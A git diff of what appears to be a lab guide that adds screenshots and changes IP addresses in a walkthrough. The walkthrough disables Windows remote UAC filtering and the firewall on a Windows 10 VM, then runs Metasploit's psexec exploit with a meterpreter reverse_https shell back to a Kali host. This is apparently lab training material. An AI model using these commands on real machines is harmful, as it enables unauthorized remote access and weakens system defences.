@@ -229,19 +229,23 @@ We need to add the required registry key on window 10 VM so that PSExec then als
 ```
 REG ADD HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\system /v LocalAccountTokenFilterPolicy /t REG_DWORD /d 1 /f
 ```
+<img width="916" height="70" alt="image" src="https://github.com/user-attachments/assets/48b18c23-ac2f-4564-acb2-a76a499a861d" />
+
 ```
 netsh advfirewall set allprofiles state off
 ```
+<img width="688" height="67" alt="image" src="https://github.com/user-attachments/assets/e546fb3e-7fd9-41ea-9cac-e7eee992893b" />
+
 ## Set up PSExex in Metasploit 
 ---
 On our Kali box 
 ```
 use exploit/windows/smb/psexec
 set payload windows/x64/meterpreter/reverse_https
-set RHOST 10.0.17.56
+set RHOST 10.0.17.58
 set SMBUSER champuser
 set SMBPASS [champuser's password]
-set LHOST 10.0.17.39
+set LHOST 10.0.17.41
 set LPORT 8443
 show options
 exploit
